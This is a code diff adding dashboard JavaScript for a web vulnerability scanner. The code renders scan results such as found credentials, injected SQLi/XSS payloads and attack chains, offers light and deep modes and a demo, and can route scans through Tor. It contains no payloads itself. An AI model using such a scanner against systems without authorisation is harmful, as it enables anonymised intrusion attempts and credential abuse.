+                    logsContainer.scrollTop = logsContainer.scrollHeight;
+                }
+
+                if (!data.result) {
+                    if (scanForm) {
+                        scanForm.style.opacity = '1';
+                        scanForm.style.pointerEvents = 'auto';
+                    }
+                    return;
+                }
+
+                // ── PERSIST result to sessionStorage so nav away doesn't lose it ──
+                if (typeof CyberState !== 'undefined') {
+                    CyberState.saveScanResult(target, data.result);
+                    CyberState.save('last_ai', data.ai_explanation || '');
+                }
+
+                if (data.result.vulnerability_results && data.result.vulnerability_results.length > 0) {
+                    // Ensure parent node 5 exists
+                    if (!nodes.get(5)) { nodes.add({ id: 5, label: 'Vulnerabilities', shape: 'star', color: '#ef4444', size: 20 }); edges.add({ from: 1, to: 5 }); }
+
+                    data.result.vulnerability_results.forEach((v, idx) => {
+                        const vId = 100 + idx;
+                        if (nodes && !nodes.get(vId)) nodes.add({ id: vId, label: v.vulnerability_type || 'Vuln', shape: 'star', color: { background: '#ef4444', border: '#fca5a5' }, size: 12, font: { color: '#fff', size: 9 } });
+                        if (edges) edges.add({ from: 5, to: vId });
+                    });
+                }
+
+                // Flash scan-complete animation on main dashboard
+                const dash = document.getElementById('mainDashboard');
+                if (dash) { dash.classList.add('scan-complete-anim'); setTimeout(() => dash.classList.remove('scan-complete-anim'), 1500); }
+
+                if (data.result.scan_id) {
+                    // Update URL without full page reload
+                    const newUrl = window.location.protocol + "//" + window.location.host + window.location.pathname + '?scan_id=' + data.result.scan_id;
+                    window.history.pushState({ path: newUrl }, '', newUrl);
+
+                    // Dynamically update the UI
+                    if (typeof updateUIDynamically === 'function') {
+                        updateUIDynamically(data.result, data.ai_explanation);
+                    } else {
+                        // Fallback if the function is not yet defined somehow
+                        setTimeout(() => { window.location.reload(); }, 1500);
+                    }
+                }
+            }
+        };
+
+        eventSource.onerror = function (e) {
+            // Don't show error immediately (EventSource auto-reconnects)
+            if (errorTimeout) return;
+
+            errorTimeout = setTimeout(() => {
+                if (eventSource.readyState === EventSource.CLOSED || eventSource.readyState === EventSource.CONNECTING) {
+                    const line = document.createElement('div');
+                    line.className = 'text-danger';
+                    line.innerHTML = `<span style="color: var(--neon-danger)">[SCAN HALTED]</span> Connection unstable or timed out. Reconnecting... <span class="blink">_</span>`;
+                    if (logsContainer) {
+                        logsContainer.appendChild(line);
+                        logsContainer.scrollTop = logsContainer.scrollHeight;
+                    }
+                }
+            }, 3000); // 3s grace period for re-sync
+        };
+    };
+
+    // UI Update Logic (The Fix for 'Scanner Going Down')
+    window.updateUIDynamically = function (result, ai_explanation) {
+        console.log("Updating UI dynamically...", result);
+        window._lastScanResult = result; // Save for local engines
+
+        const escapeHTML = (str) => {
+            if (str === null || str === undefined) return '';
+            return String(str).replace(/[&<>'"]/g, match => {
+                const map = { '&': '&amp;', '<': '&lt;', '>': '&gt;', "'": '&#39;', '"': '&quot;' };
+                return map[match];
+            });
+        };
+
+        // 1. Reset the Top Panel (Hide terminal, show stats)
+        const overlay = document.getElementById('liveAnimationOverlay');
+        if (overlay) overlay.style.display = 'none';
+        const statsGrid = document.getElementById('statsGrid');
+        if (statsGrid) statsGrid.style.display = 'grid';
+
+        // 2. Show the Results Panel
+        document.getElementById('idleTerminal').style.display = 'none';
+        document.getElementById('resultsContent').style.display = 'block';
+
+        // 3. Populate Basic Info
+        document.getElementById('res_ip').innerText = result.ip || 'Unknown';
+        document.getElementById('res_status').innerText = (result.status || 'Success') + (result.response_time ? ` (${result.response_time}s)` : '');
+        document.getElementById('res_tech').innerText = (result.server || 'Unknown') + ' / ' + (result.technology || 'Unknown');
+        document.getElementById('res_security').innerText = result.security || 'Checking...';
+        document.getElementById('res_ssl_issuer').innerText = result.ssl_issuer || 'Unknown';
+        document.getElementById('res_ssl_expiry').innerText = result.ssl_expiry || 'Unknown';
+        document.getElementById('res_redirect').innerText = result.redirect_https || 'False';
+        document.getElementById('res_waf').innerText = result.waf || 'None Detected';
+        document.getElementById('res_cookies').innerText = result.cookies_secure || 'No';
+        document.getElementById('res_tls').innerText = result.tls || 'False';
+        document.getElementById('res_dns').innerText = Array.isArray(result.dns_records) ? result.dns_records.join(', ') : (result.dns_records || 'None');
+        document.getElementById('res_cms').innerText = result.cms_info || 'Unknown';
+
+        // 4. Subdomains
+        const subEl = document.getElementById('res_subdomains');
+        if (subEl) {
+            const subs = result.subdomains || [];
+            subEl.innerHTML = subs.length > 0
+                ? subs.map(s => `- ${escapeHTML(s)}<br>`).join('')
+                : 'None Found';
+        }
+
+        // 5. Fuzzed Files
+        const fuzzEl = document.getElementById('res_fuzzed');
+        if (fuzzEl) {
+            const files = result.fuzzed_files || [];
+            fuzzEl.innerHTML = files.length > 0
+                ? files.map(f => `- ${escapeHTML(f)}<br>`).join('')
+                : 'None Found';
+        }
+
+        // 6. Crawler Data
+        const crawler = result.crawler_data || {};
+        const crawledPagesEl = document.getElementById('res_crawled_pages');
+        if (crawledPagesEl) crawledPagesEl.innerText = crawler.crawled_pages || 0;
+
+        const endpointsEl = document.getElementById('res_endpoints');
+        if (endpointsEl) {
+            const eps = crawler.endpoints || [];
+            endpointsEl.innerHTML = eps.length > 0
+                ? eps.map(e => `- ${escapeHTML(e)}<br>`).join('')
+                : 'No Internal Links Found';
+        }
+        const paramsEl = document.getElementById('res_params');
+        if (paramsEl) {
+            const params = crawler.parameters || [];
+            paramsEl.innerText = params.length > 0 ? params.join(', ') : 'None Detected';
+        }
+
+        // 7. Auth Creds
+        const authEl = document.getElementById('res_auth');
+        if (authEl) {
+            const creds = result.auth_creds || [];
+            if (creds.length > 0) {
+                authEl.innerHTML = creds.map(c => {
+                    const user = Array.isArray(c) ? c[0] : (c.username || c[0] || '?');
+                    const pass = Array.isArray(c) ? c[1] : (c.password || c[1] || '?');
+                    return `- [VULNERABLE] User: ${escapeHTML(user)} | Pass: ${escapeHTML(pass)}<br>`;
+                }).join('');
+            } else {
+                authEl.innerHTML = `<span style="color:var(--neon-green)">None Detected</span>`;
+            }
+        }
+
+        // 8. File Upload
+        const uploadForm = result.file_upload_data;
+        const uploadFormEl = document.getElementById('res_upload_form');
+        if (uploadFormEl) {
+            const found = uploadForm && uploadForm.form_found;
+            uploadFormEl.innerText = found ? 'Yes' : 'No';
+            uploadFormEl.style.color = found ? 'var(--neon-purple)' : 'var(--neon-green)';
+        }
+        const uploadBypassEl = document.getElementById('res_upload_bypass');
+        if (uploadBypassEl) {
+            uploadBypassEl.innerText = (uploadForm && uploadForm.details) ? uploadForm.details : 'Not Vulnerable';
+        }
+
+        // 9. CVE Data
+        const cveEl = document.getElementById('res_cves');
+        if (cveEl) {
+            const cveData = result.cve_data || {};
+            if (typeof cveData === 'object' && !Array.isArray(cveData) && Object.keys(cveData).length > 0) {
+                let html = '';
+                for (const [tech, cves] of Object.entries(cveData)) {
+                    html += `<b style="color:var(--neon-purple);">${escapeHTML(tech)}</b>:<br>`;
+                    if (Array.isArray(cves)) {
+                        cves.forEach(cve => {
+                            const isCveId = typeof cve === 'string' && cve.includes('CVE-');
+                            html += `&nbsp;&nbsp;- <span class="${isCveId ? 'text-danger' : 'text-muted'}">${escapeHTML(cve)}</span><br>`;
+                        });
+                    } else {
+                        html += `&nbsp;&nbsp;- <span class="text-muted">${escapeHTML(cves)}</span><br>`;
+                    }
+                }
+                cveEl.innerHTML = html;
+            } else if (Array.isArray(cveData) && cveData.length > 0) {
+                cveEl.innerHTML = cveData.map(c => typeof c === 'object'
+                    ? `<span class="text-danger">${escapeHTML(c.id || 'CVE')} ${c.severity ? '[' + escapeHTML(c.severity) + ']' : ''} \u2014 ${escapeHTML((c.description || '').substring(0, 80))}</span><br>`
+                    : `<span class="text-danger">  - ${escapeHTML(c)}</span><br>`
+                ).join('');
+            } else {
+                cveEl.innerHTML = `<span style="color:var(--neon-green)">No CVEs Detected</span>`;
+            }
+        }
+
+        // 10. Vulnerability Table
+        const vulns = result.vulnerability_results || [];
+        const vulnWrap = document.getElementById('res_vuln_table_wrap');
+        const vulnTbody = document.getElementById('res_vuln_tbody');
+        if (vulnTbody) {
+            if (vulns.length > 0) {
+                if (vulnWrap) vulnWrap.style.display = 'block';
+                vulnTbody.innerHTML = vulns.map(v => {
+                    const ctx = v.context || (v.db_type ? 'DB: ' + v.db_type : (v.payload_type || '\u2014'));
+                    const sevCap = v.severity ? v.severity.charAt(0).toUpperCase() + v.severity.slice(1).toLowerCase() : 'Low';
+                    return `<tr style="border-bottom:1px solid rgba(255,255,255,0.05);">
+                        <td style="padding:10px;">${escapeHTML(v.vulnerability_type || '')}</td>
+                        <td style="padding:10px;color:var(--neon-purple);">${escapeHTML(v.parameter || '')}</td>
+                        <td style="padding:10px;color:var(--neon-success);font-size:0.8rem;">${escapeHTML(v.description || 'No classification')}</td>
+                        <td style="padding:10px;font-size:0.78rem;color:#94a3b8;">${escapeHTML(ctx)}</td>
+                        <td style="padding:10px;"><code>${escapeHTML(v.payload || '')}</code></td>
+                        <td style="padding:10px;"><span class="level risk-${escapeHTML(sevCap)}">${escapeHTML(v.severity || 'LOW')}</span></td>
+                    </tr>`;
+                }).join('');
+            } else {
+                if (vulnWrap) vulnWrap.style.display = 'none';
+            }
+        }
+
+        // 11. Vulnerability Cards
+        const vulnCardsEl = document.getElementById('res_vuln_cards');
+        if (vulnCardsEl) {
+            if (vulns.length > 0) {
+                vulnCardsEl.innerHTML = vulns.map(v => {
+                    const isHigh = (v.severity || '').toUpperCase() === 'HIGH';
+                    const borderCol = isHigh ? '#ef4444' : '#f59e0b';
+                    const sevCap = v.severity ? v.severity.charAt(0).toUpperCase() + v.severity.slice(1).toLowerCase() : 'Low';
+                    const evidence = v.error_message || v.evidence || '';
+                    return `<div class="vuln-box ${isHigh ? 'high-risk' : 'med-risk'}"
+                        style="margin-bottom:15px;padding:15px;border-left:4px solid ${borderCol};background:rgba(0,0,0,0.2);">
+                        <div style="display:flex;justify-content:space-between;align-items:flex-start;margin-bottom:10px;">
+                            <b style="color:${borderCol};font-size:1.1rem;"><i class="fa-solid fa-triangle-exclamation"></i> ${escapeHTML(v.vulnerability_type || 'Unknown')}</b>
+                            <span class="level risk-${escapeHTML(sevCap)}">${escapeHTML(v.severity || 'LOW')}</span>
+                        </div>
+                        <div style="font-size:0.9rem;color:#e2e8f0;line-height:1.6;">
+                            <p style="margin:5px 0;"><span class="term-label">TARGET_ENDPOINT:</span> <span style="color:var(--neon-blue);">${escapeHTML(v.target_url || '')}</span></p>
+                            <p style="margin:5px 0;"><span class="term-label">VULNERABLE_PARAM:</span> <span style="color:var(--neon-purple);">${escapeHTML(v.parameter || '')}</span> (${escapeHTML(v.method || '')})</p>
+                            <p style="margin:5px 0;"><span class="term-label">INJECTED_PAYLOAD:</span> <code style="background:rgba(255,255,255,0.1);padding:2px 6px;border-radius:4px;color:#60a5fa;">${escapeHTML(v.payload || '')}</code></p>
+                            <p style="margin:5px 0;"><span class="term-label">PAYLOAD_DESCRIPTION:</span> <span style="color:var(--neon-success);">${escapeHTML(v.description || 'No description available')}</span></p>
+                            ${evidence ? `<div style="margin-top:10px;padding:10px;background:#000;border:1px solid rgba(255,255,255,0.1);border-radius:4px;">
+                                <span class="term-label" style="display:block;margin-bottom:5px;font-size:0.75rem;text-transform:uppercase;color:#94a3b8;">Raw Evidence / Response Fragment:</span>
+                                <code style="color:#4ade80;font-size:0.85rem;word-break:break-all;">${escapeHTML(evidence)}</code>
+                            </div>` : ''}
+                        </div>
+                    </div>`;
+                }).join('');
+            } else {
+                vulnCardsEl.innerHTML = `<span style="color:var(--neon-green)">No SQLi or XSS Vulnerabilities Detected</span>`;
+            }
+        }
+
+        // 12. AI Explanation (inline + outer panel)
+        const aiText = ai_explanation || 'AI analysis completed.';
+        const aiInline = document.getElementById('res_ai_inline');
+        if (aiInline) aiInline.innerText = aiText;
+        const aiPanel = document.getElementById('aiAnalysisPanel');
+        const aiPanelText = document.getElementById('res_ai_panel');
+        if (aiPanel) aiPanel.style.display = 'block';
+        if (aiPanelText) aiPanelText.innerText = aiText;
+
+        // 13. Show Attack Chain Panel & update all links
+        if (result.scan_id) {
+            const acPanel = document.getElementById('attackChainPanel');
+            if (acPanel) acPanel.style.display = 'block';
+
+            const chainLoading = document.getElementById('chainLoadingState');
+            if (chainLoading) {
+                chainLoading.style.display = 'flex';
+                chainLoading.innerHTML = '<i class="fa-solid fa-spinner fa-spin" style="color:var(--neon-blue);"></i> Initiating heuristic rule engine...';
+            }
+            const chainResultsEl = document.getElementById('chainResults');
+            if (chainResultsEl) chainResultsEl.style.display = 'none';
+
+            // Action buttons in Threat Map panel
+            const p2btns = document.getElementById('p2ActionButtons');
+            if (p2btns) p2btns.style.display = 'flex';
+            const topoLink = document.getElementById('p2_topology_link');
+            if (topoLink) topoLink.href = `/topology/${result.scan_id}`;
+            const pdfLink = document.getElementById('p2_pdf_link');
+            if (pdfLink) pdfLink.href = `/generate_report/${result.scan_id}`;
+            const monBtn = document.getElementById('monitorBtn');
+            if (monBtn) monBtn.onclick = function () { addToMonitor(result.url || ''); };
+
+            // Links inside attack chain panel header
+            const chainTopoLink = document.getElementById('chain_topology_link');
+            if (chainTopoLink) chainTopoLink.href = `/topology/${result.scan_id}`;
+            const chainPdfLink = document.getElementById('chain_pdf_link');
+            if (chainPdfLink) chainPdfLink.href = `/generate_report/${result.scan_id}`;
+        }
+
+        // 14. Update Metrics Bottom Row
+        document.getElementById('metric_https').innerText = result.https || (result.tls ? 'Enabled' : 'Not Enabled');
+        document.getElementById('metric_ip').innerText = result.ip || 'Unknown';
+        const riskEl = document.getElementById('metric_risk');
+        riskEl.innerText = result.risk || 'Low';
+        riskEl.className = 'metric-value risk-' + (result.risk || 'Low').toLowerCase().replace(/^\w/, c => c.toUpperCase());
+
+        const portsEl = document.getElementById('metric_ports');
+        if (result.ports && result.ports.length > 0) {
+            portsEl.innerText = Array.isArray(result.ports) ? result.ports.join(', ') : result.ports;
+        } else {
+            portsEl.innerText = 'None / Timeout';
+        }
+
+        // 15. Update Risk Chart
+        if (typeof Chart !== 'undefined') {
+            updateRiskChart(parseInt(result.security_score) || 0, result.vulnerability_results || []);
+        }
+
+        // 16. Re-init Attack Chains (from Phase 2)
+        if (typeof loadAttackChains === 'function') {
+            P2_SCAN_ID = result.scan_id || 0;
+            if (typeof P2_SCAN_URL !== 'undefined') P2_SCAN_URL = result.url || '';
+            console.log("Triggering loadAttackChains with ID:", P2_SCAN_ID);
+            loadAttackChains(result);
+        }
+
+        // 17. Update scanDataStorage for JSON download
+        const storage = document.getElementById('scanDataStorage');
+        if (storage) {
+            storage.setAttribute('data-scan-info', JSON.stringify(result));
+        }
+
+        // 18. Restore scan form opacity
+        const scanForm = document.getElementById('scanForm');
+        if (scanForm) {
+            scanForm.style.opacity = '1';
+            scanForm.style.pointerEvents = 'auto';
+        }
+
+        // 19. Scroll content-area to show results panel
+        setTimeout(function () {
+            const terminalPanel = document.getElementById('terminalPanel');
+            const contentArea = document.querySelector('.content-area');
+            if (terminalPanel && contentArea) {
+                const panelTop = terminalPanel.getBoundingClientRect().top
+                    - contentArea.getBoundingClientRect().top
+                    + contentArea.scrollTop;
+                contentArea.scrollTo({ top: panelTop - 16, behavior: 'smooth' });
+            }
+        }, 500); // Increased delay for layout stabilization
+    };
+
+    // NEW: Set placeholders during scan
+    window.setScanningState = function (target) {
+        // 1. Show results panel and hide idle message
+        const idle = document.getElementById('idleTerminal');
+        if (idle) idle.style.display = 'none';
+        const results = document.getElementById('resultsContent');
+        if (results) results.style.display = 'block';
+
+        // 2. Clear previous results with "Scanning..." placeholders
+        const placeholders = {
+            'res_ip': 'Scanning...', 'res_status': 'Wait...', 'res_tech': 'Analyzing...',
+            'res_security': '...', 'res_ssl_issuer': '...', 'res_ssl_expiry': '...',
+            'res_redirect': '...', 'res_waf': 'Checking...', 'res_cookies': '...',
+            'res_tls': '...', 'res_dns': '...', 'res_cms': 'Detecting...',
+            'metric_https': '...', 'metric_ip': '...', 'metric_risk': 'Scanning...',
+            'metric_ports': '...'
+        };
+
+        for (const [id, val] of Object.entries(placeholders)) {
+            const el = document.getElementById(id);
+            if (el) el.innerText = val;
+        }
+
+        // 3. Clear lists
+        ['res_subdomains', 'res_fuzzed', 'res_endpoints', 'res_auth', 'res_cves'].forEach(id => {
+            const el = document.getElementById(id);
+            if (el) el.innerHTML = '<span style="color:var(--text-muted); font-style:italic;">[ SCANNING IN PROGRESS ]</span>';
+        });
+
+        const vulnTable = document.getElementById('res_vuln_table_wrap');
+        if (vulnTable) vulnTable.style.display = 'none';
+        const vulnCards = document.getElementById('res_vuln_cards');
+        if (vulnCards) vulnCards.innerHTML = '<span style="color:var(--text-muted);">Awaiting findings...</span>';
+
+        // 4. Update Risk Gauge to "Scanning" state
+        if (typeof updateRiskChart === 'function') {
+            updateRiskChart(null, []);
+        }
+
+        // 5. Hide Phase 2 panels until done
+        const acPanel = document.getElementById('attackChainPanel');
+        if (acPanel) acPanel.style.display = 'none';
+        const aiPanel = document.getElementById('aiAnalysisPanel');
+        if (aiPanel) aiPanel.style.display = 'none';
+    };
+
+    function updateRiskChart(score, vulnResults) {
+        console.log("[CHART] Updating chart with score:", score);
+        // ── Ensure container shows, placeholder hides ──────────────────
+        const container = document.getElementById('chartContainer');
+        const awaiting = document.getElementById('awaitingScore');
+        if (awaiting) { awaiting.style.display = 'none'; }
+        if (container) {
+            container.style.display = 'block';
+            container.style.position = 'relative';
+            container.style.width = '200px';
+            container.style.height = '200px';
+        }
+
+        const riskChartEl = document.getElementById('riskChart');
+        if (!riskChartEl) return;
+
+        // Ensure canvas has clear dimensions for Chart.js
+        riskChartEl.width = 200;
+        riskChartEl.height = 200;
+
+        const ctx = riskChartEl.getContext('2d');
+        if (!ctx) return;
+
+        // ── Score & label ───────────────────────────────────────────────
+        const scoreEl = document.getElementById('scoreText');
+        if (scoreEl) scoreEl.textContent = score;
+
+        const levelText = document.getElementById('riskLevelText');
+        let risk = 'Low', riskClass = 'level risk-Low';
+        if (score < 40) { risk = 'Critical'; riskClass = 'level risk-CRITICAL'; }
+        else if (score < 60) { risk = 'High'; riskClass = 'level risk-High'; }
+        else if (score < 80) { risk = 'Medium'; riskClass = 'level risk-Medium'; }
+        if (levelText) { levelText.textContent = risk; levelText.className = riskClass; }
+
+        const sub = document.getElementById('gaugeSubtitle');
+        if (sub) sub.textContent = 'Security Score — ' + score + '/100';
+
+        // ── Colour scheme based on score ────────────────────────────────
+        let arcColor, arcShadow;
+        if (score === null) {
+            // Scanning state
+            arcColor = ['#3b82f6', '#1d4ed8'];
+            arcShadow = 'rgba(59,130,246,0.3)';
+            if (scoreEl) scoreEl.textContent = "??";
+            if (levelText) {
+                levelText.textContent = "SCANNING";
+                levelText.className = "level risk-Low";
+                levelText.style.color = "var(--neon-blue)";
+            }
+            score = 100; // Visual full circle or empty? Let's go with 100 for a solid ring
+        } else {
+            if (levelText) levelText.style.color = ""; // Reset custom color
+            if (score < 40) { arcColor = ['#ff2d55', '#ef4444']; arcShadow = 'rgba(255,45,85,.6)'; }
+            else if (score < 60) { arcColor = ['#f87171', '#fb923c']; arcShadow = 'rgba(248,113,113,.5)'; }
+            else if (score < 80) { arcColor = ['#fbbf24', '#f59e0b']; arcShadow = 'rgba(251,191,36,.5)'; }
+            else { arcColor = ['#10b981', '#06b6d4']; arcShadow = 'rgba(16,185,129,.5)'; }
+        }
+
+        const grad = ctx.createLinearGradient(0, 0, 200, 200);
+        grad.addColorStop(0, arcColor[0]);
+        grad.addColorStop(1, arcColor[1]);
+
+        // ── Draw / redraw chart ─────────────────────────────────────────
+        if (window.myRiskChart) { window.myRiskChart.destroy(); window.myRiskChart = null; }
+
+        window.myRiskChart = new Chart(ctx, {
+            type: 'doughnut',
+            data: {
+                datasets: [{
+                    data: [score, 100 - score],
+                    backgroundColor: [grad, 'rgba(10,15,40,0.6)'],
+                    borderWidth: 0,
+                    hoverOffset: 0,
+                }]
+            },
+            options: {
+                cutout: '76%',
+                rotation: -90,
+                plugins: {
+                    legend: { display: false },
+                    tooltip: { enabled: false },
+                },
+                animation: {
+                    animateRotate: true,
+                    animateScale: false,
+                    duration: 1200,
+                    easing: 'easeOutQuart',
+                },
+                onResize: null,
+            }
+        });
+
+        // ── Breakdown bars ──────────────────────────────────────────────
+        const bd = document.getElementById('scoreBreakdown');
+        if (bd) {
+            const vs = vulnResults || [];
+            const total = Math.max(vs.length, 1);
+            const crit = vs.filter(v => (v.severity || '').toUpperCase() === 'CRITICAL').length;
+            const high = vs.filter(v => (v.severity || '').toUpperCase() === 'HIGH').length;
+            const med = vs.filter(v => (v.severity || '').toUpperCase() === 'MEDIUM').length;
+            const low = vs.filter(v => (v.severity || '').toUpperCase() === 'LOW').length;
+            bd.style.display = 'flex';
+            const row = (label, count, cls, col) =>
+                count === 0 ? '' :
+                    `<div class="breakdown-row">
+                <span class="breakdown-label" style="color:${col};">${label}</span>
+                <span class="breakdown-count" style="color:${col};">${count}</span>
+                <div class="breakdown-bar-bg">
+                  <div class="breakdown-bar-fill ${cls}" style="width:${Math.round(count / total * 100)}%;"></div>
+                </div>
+              </div>`;
+            bd.innerHTML =
+                row('Crit', crit, 'fill-critical', 'var(--sev-crit)') +
+                row('High', high, 'fill-high', 'var(--sev-high)') +
+                row('Medium', med, 'fill-medium', 'var(--sev-med)') +
+                row('Low', low, 'fill-low', 'var(--sev-low)') ||
+                '<div style="color:var(--sev-low);font-size:0.75rem;font-family:var(--f-mono);">✓ No findings</div>';
+        }
+    }
+
+    // ── Scan Mode Toggle (pentest-tools style) ────────────────────────────
+    window._scanMode = 'light';
+    window.setScanMode = function (mode) {
+        window._scanMode = mode;
+        const input = document.getElementById('scanMode');
+        input.value = mode;
+        input.dispatchEvent(new Event('input', { bubbles: true }));
+
+        const lightBtn = document.getElementById('modeLightBtn');
+        const deepBtn = document.getElementById('modeDeepBtn');
+        const covDeep = ['covDeep1', 'covDeep2', 'covDeep3', 'covDeep4'];
+
+        if (mode === 'light') {
+            lightBtn.style.borderWidth = '2px';
+            lightBtn.style.opacity = '1';
+            deepBtn.style.borderWidth = '1px';
+            deepBtn.style.opacity = '0.55';
+            covDeep.forEach(id => {
+                const el = document.getElementById(id);
+                if (el) { el.classList.remove('enabled'); el.classList.add('disabled'); }
+            });
+            document.getElementById('mainScanBtn').innerHTML =
+                '<i class="fa-solid fa-bolt"></i> LIGHT SCAN — Start';
+        } else {
+            deepBtn.style.borderWidth = '2px';
+            deepBtn.style.opacity = '1';
+            lightBtn.style.borderWidth = '1px';
+            lightBtn.style.opacity = '0.55';
+            covDeep.forEach(id => {
+                const el = document.getElementById(id);
+                if (el) { el.classList.remove('disabled'); el.classList.add('enabled'); }
+            });
+            document.getElementById('mainScanBtn').innerHTML =
+                '<i class="fa-solid fa-radiation"></i> DEEP SCAN — Start';
+        }
+    };
+    setScanMode('light'); // default on load — light is faster and safer
+
+    // ── Scan progress bar animation ───────────────────────────────────────
+    window._progressTimer = null;
+    window.startProgressBar = function (totalMs) {
+        const track = document.getElementById('scanProgressTrack');
+        const fill = document.getElementById('scanProgressFill');
+        if (!track || !fill) return;
+        track.style.display = 'block';
+
+        const startTime = Date.now();
+        if (window._progressTimer) clearInterval(window._progressTimer);
+
+        window._progressTimer = setInterval(() => {
+            const elapsed = Date.now() - startTime;
+            let pct = (elapsed / totalMs) * 92;
+            if (pct > 92) pct = 92;
+            fill.style.width = pct + '%';
+            if (pct >= 92) clearInterval(window._progressTimer);
+        }, 500);
+    };
+
+    (function () {
+        const form = document.getElementById('scanForm');
+        if (!form) return;
+        form.addEventListener('submit', function () {
+            const isLight = window._scanMode === 'light';
+            // UI says Light is ~30s, Deep is ~3-5m (180s+). Let's animate appropriately.
+            window.startProgressBar(isLight ? 12000 : 200000);
+        });
+    })();
+
+    // Fast Demo Scan Logic
+    window.runDemoScan = function () {
+        const target = document.getElementById('targetUrl').value || "demo.cyberscanner.local";
+        document.getElementById('targetUrl').value = target;
+
+        window.startProgressBar(3000);
+
+        const scanForm = document.getElementById('scanForm');
+        if (scanForm) {
+            scanForm.style.opacity = '0.5';
+            scanForm.style.pointerEvents = 'none';
+        }
+
+        const statsGrid = document.getElementById('statsGrid');
+        if (statsGrid) statsGrid.style.display = 'none';
+
+        document.getElementById('liveAnimationOverlay').style.display = 'block';
+        const logs = document.getElementById('liveLogs');
+        if (logs) logs.innerHTML = '<div style="color:var(--neon-blue)">[INFO] Initializing Fast Demo Scan...</div>';
+
+        window.initThreatMap(target);
+        if (typeof setScanningState === 'function') setScanningState(target);
+
+        setTimeout(() => {
+            if (logs) {
+                logs.innerHTML += '<div style="color:var(--neon-purple)">[PROGRESS] Target recognized. Bypassing deep traversal...</div>';
+                logs.innerHTML += '<div style="color:var(--neon-success)">[DONE] Recon & Threat analysis complete.</div>';
+            }
+
+            const demoResult = {
+                scan_id: 9999,
+                url: target,
+                ip: "192.168.1.100",
+                status: "200 OK",
+                response_time: "0.08",
+                server: "Nginx/1.24",
+                technology: "React, Node.js",
+                security: "headers: secure",
+                ssl_issuer: "Let's Encrypt",
+                ssl_expiry: "2026-12-31",
+                redirect_https: "True",
+                waf: "Cloudflare (Simulated)",
+                cookies_secure: "Yes",
+                tls: "TLSv1.3",
+                dns_records: ["A: 192.168.1.100"],
+                cms_info: "Custom Application",
+                https: "Enabled",
+                risk: "Low",
+                ports: ["80", "443", "8080"],
+                security_score: 92,
+                subdomains: ["api." + target, "dev." + target, "staging." + target],
+                fuzzed_files: ["/.env (403 Forbidden)", "/admin (401 Unauthorized)"],
+                vulnerability_results: [
+                    { vulnerability_type: "Information Disclosure (Simulated)", severity: "LOW", target_url: target, evidence: "Exposed API version headers" }
+                ]
+            };
+
+            setTimeout(() => {
+                const ai_msg = "This is a simulated AI analysis demonstrating the fast response format without executing live network requests. The target appears generally secure in this synthetic dataset.";
+
+                if (typeof CyberState !== 'undefined') {
+                    CyberState.saveScanResult(target, demoResult);
+                    CyberState.save('last_ai', ai_msg);
+                }
+                window.updateUIDynamically(demoResult, ai_msg);
+                window.populateMapFromResult(target, demoResult);
+
+                // Show a banner indicating demo mode
+                const dynArea = document.getElementById('dynamicProgressArea');
+                if (dynArea) {
+                    const notice = document.createElement('div');
+                    notice.style = "grid-column: 1 / -1; background: rgba(0,212,255,0.1); border: 1px solid var(--neon-blue); padding: 10px; text-align: center; color: var(--neon-blue); font-family: var(--font-mono); border-radius: 4px; margin-bottom: 15px;";
+                    notice.innerHTML = "<i class='fa-solid fa-info-circle'></i> FAST DEMO MODE: Results are simulated for demonstration.";
+                    dynArea.parentNode.insertBefore(notice, dynArea);
+                }
+            }, 800);
+        }, 600);
+    };
+
+    // Initialize Scanner UI and Events
+    function initScannerHome() {
+        const scanForm = document.getElementById('scanForm');
+        if (scanForm) {
+            scanForm.removeEventListener('submit', window.handleHomeScanSubmit);
+            window.handleHomeScanSubmit = function (e) {
+                e.preventDefault();
+                window.runScan(false);
+            };
+            scanForm.addEventListener('submit', window.handleHomeScanSubmit);
+        }
+
+        // ── Show restore banner if previous scan exists and no current result ──
+        const hasResult = document.getElementById('scanDataStorage');
+        if (!hasResult && typeof CyberState !== 'undefined') {
+            const last = CyberState.getLastScan(null);
+            if (last && last.url) {
+                const banner = document.getElementById('cs_restore_banner');
+                const msg = document.getElementById('cs_restore_msg');
+                if (banner && msg) {
+                    const shortUrl = last.url.replace('https://', '').replace('http://', '').split('/')[0];
+                    const score = last.data && last.data.security_score;
+                    const risk = last.data && last.data.risk || 'low';
+                    msg.innerHTML = `Previous scan: <strong style="color:#fff;">${shortUrl}</strong> &nbsp;<span class="risk-badge risk-${risk}">${score}/100</span>`;
+                    banner.style.display = 'flex';
+                    // Wire restore button
+                    window.csRestoreLastScan = function () {
+                        if (last.data && last.data.scan_id) {
+                            window.location.href = `/?scan_id=${last.data.scan_id}`;
+                        }
+                    };
+                }
+            }
+        }
+
+        // ── Staggered entrance animation for panels ──
+        document.querySelectorAll('.panel, .metric-card').forEach((el, i) => {
+            el.style.animationDelay = (i * 0.05) + 's';
+        });
+
+        // ── Auto-populate Threat Map if result exists ──
+        const scanDataStorage = document.getElementById('scanDataStorage');
+        if (scanDataStorage && scanDataStorage.getAttribute('data-scan-info')) {
+            try {
+                const resultData = JSON.parse(scanDataStorage.getAttribute('data-scan-info'));
+                if (resultData && resultData.url) {
+                    window.populateMapFromResult(resultData.url, resultData);
+                }
+            } catch (e) { console.error("Map population error:", e); }
+        }
+    }
+
+    initScannerHome();
+    window.addEventListener('contentUpdated', initScannerHome);
+
+    // Live Proxy Badge Update
+    function updateProxyBadge() {
+        const proxyInput = document.getElementById('proxyUrl');
+        const badge = document.getElementById('proxy_status_badge');
+        const val = document.getElementById('proxy_badge_val');
+
+        if (proxyInput && badge) {
+            if (proxyInput.value.trim().length > 0) {
+                badge.style.display = 'flex';
+                val.innerText = 'ON (MANUAL)';
+                val.style.color = 'var(--neon-success)';
+            } else {
+                // Check if global settings have proxy enabled (async fetch)
+                fetch('/api/tor-status') // We can use this to see if Tor port is auto-detected
+                    .then(r => r.json())
+                    .then(data => {
+                        if (data.status === 'online') {
+                            badge.style.display = 'flex';
+                            val.innerText = 'ON (TOR AUTO)';
+                            val.style.color = 'var(--neon-success)';
+                        } else {
+                            badge.style.display = 'none';
+                        }
+                    }).catch(() => {
+                        badge.style.display = 'none';
+                    });
+            }
+        }
+    }
+    document.getElementById('proxyUrl').addEventListener('input', updateProxyBadge);
+    document.addEventListener('DOMContentLoaded', updateProxyBadge);
+
+    // Threat Map On/Off toggler
+    window.toggleThreatMap = function() {
+        const btn = document.getElementById('threatMapToggle');
+        const container = document.getElementById('threatMap');
+        const nextDiv = container.nextElementSibling; // div containing description and legend
+        
+        if (container.style.display === 'none') {
